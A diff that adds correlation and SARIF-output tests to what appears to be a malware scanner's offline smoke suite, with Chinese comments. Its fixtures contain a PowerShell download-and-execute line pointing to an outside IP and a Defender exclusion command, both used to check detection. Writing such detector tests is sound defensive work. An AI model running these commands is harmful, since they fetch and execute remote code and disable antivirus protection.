@@ -278,6 +278,99 @@ def check_motw():
     print(f"[ok] motw · {'ADS 真实写入并只留一个 ZoneId' if os.name == 'nt' else '非 Windows 明确不支持且不落别名文件'}")
 
 
+def check_correlation():
+    """能力/指标关联：两类同现升一级，只有能力降一级，只有指标不动。"""
+    import tempfile
+    import scanner
+
+    with tempfile.TemporaryDirectory() as tmp:
+        root = Path(tmp)
+        (root / "plain.py").write_text(
+            "import subprocess\nsubprocess.Popen(cmd, shell=True)\n", encoding="utf-8")
+        (root / "chain.ps1").write_text(
+            "IEX (New-Object Net.WebClient).DownloadString('http://1.2.3.4:8080/a.ps1')\n", encoding="utf-8")
+        (root / "av.txt").write_text("Add-MpPreference -ExclusionPath C:\\\\\n", encoding="utf-8")
+
+        res = scanner.scan_path(root, use_av=False)
+        by_name = {Path(r["path"]).name: r for r in res["files"]}
+
+        plain = by_name["plain.py"]
+        assert plain["correlation"]["mode"] == "capability-only", plain["correlation"]
+        dyn = next(f for f in plain["findings"] if f["rule"] == "dyn-eval")
+        assert dyn["severity"] == "low" and dyn["correlation"] == "downgraded", dyn
+
+        chain = by_name["chain.ps1"]
+        assert chain["correlation"]["mode"] == "chain", chain["correlation"]
+        assert any(f["severity"] == "critical" for f in chain["findings"]), chain["findings"]
+
+        ind = by_name["av.txt"]
+        assert ind["correlation"]["mode"] == "indicator-only", ind["correlation"]
+        tamper = next(f for f in ind["findings"] if f["rule"] == "av-tamper")
+        assert tamper["severity"] == "critical" and "correlation" not in tamper, tamper
+
+        assert res["correlation"] == {"chain": 1, "capability_only": 1}, res["correlation"]
+        assert any("降一级" in n for n in res["notes"]), res["notes"]
+
+    print("[ok] correlation · 能力+指标升级 / 只有能力降级 / 只有指标不动")
+
+
+def check_sarif():
+    """SARIF 2.1.0：结构合法、级别映射对、URI 是相对路径且不带反斜杠。"""
+    import subprocess
+    import tempfile
+    import scanner
+
+    # 临时目录放在仓库里：本机沙箱只放行工作目录，放系统 TEMP 的话子进程读不到自己的文件
+    with tempfile.TemporaryDirectory(dir=ROOT / "tests") as tmp:
+        root = Path(tmp)
+        (root / "chain.ps1").write_text(
+            "IEX (New-Object Net.WebClient).DownloadString('http://1.2.3.4:8080/a.ps1')\n", encoding="utf-8")
+        res = scanner.scan_path(root, use_av=False)
+        payload = scanner.to_sarif(res, base=root)
+
+        assert payload["version"] == "2.1.0" and payload["$schema"].endswith("sarif-2.1.0.json"), payload["version"]
+        run = payload["runs"][0]
+        assert run["tool"]["driver"]["name"] == "github-safe-fetch"
+        assert "version" not in run["tool"]["driver"], "版本号只留一处，不在 SARIF 里另抄"
+        assert run["properties"]["verdict"] == res["verdict"]
+        assert len(run["results"]) == sum(len(r["findings"]) for r in res["files"])
+        assert run["tool"]["driver"]["rules"], "规则表不能空"
+        for row in run["results"]:
+            assert row["level"] in ("error", "warning", "note"), row
+            assert row["ruleId"] and row["message"]["text"]
+            uri = row["locations"][0]["physicalLocation"]["artifactLocation"]["uri"]
+            assert uri == "chain.ps1", uri
+
+        # 规则 id 必须是规则表里声明过的
+        declared = {r["id"] for r in run["tool"]["driver"]["rules"]}
+        assert {row["ruleId"] for row in run["results"]} <= declared
+
+        # 走一次真实的 CLI 代码路径。不另起进程：本机沙箱不给孙进程读工作目录外的文件，
+        # 那样测出来的是沙箱的脾气，不是我们的 bug。
+        import argparse
+        import contextlib
+        import io
+
+        spec = importlib.util.spec_from_file_location("gh_safe_mod_scan", smoke.CLI)
+        mod = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(mod)
+
+        dest = root / "out" / "scan.sarif"
+        ns = argparse.Namespace(target=str(root), no_av=True, sarif=str(dest), vt=False, vt_key=None)
+        buf = io.StringIO()
+        try:
+            with contextlib.redirect_stdout(buf):
+                mod.cmd_scan(ns)
+        except SystemExit as exc:
+            assert exc.code == 0, exc.code
+        printed = json.loads(buf.getvalue())
+        assert printed["sarif"]["path"] and printed["sarif"]["results"] >= 1, printed.get("sarif")
+        written = json.loads(dest.read_text(encoding="utf-8"))
+        assert written["version"] == "2.1.0" and written["runs"][0]["results"], written
+
+    print("[ok] sarif · 2.1.0 结构 / error|warning|note 映射 / 相对 URI / CLI --sarif 真出文件")
+
+
 if __name__ == "__main__":
     smoke.check_invariants()
     smoke.check_integrations()
@@ -286,4 +379,6 @@ if __name__ == "__main__":
     check_vt()
     check_cap()
     check_motw()
+    check_correlation()
+    check_sarif()
     print("offline ok")
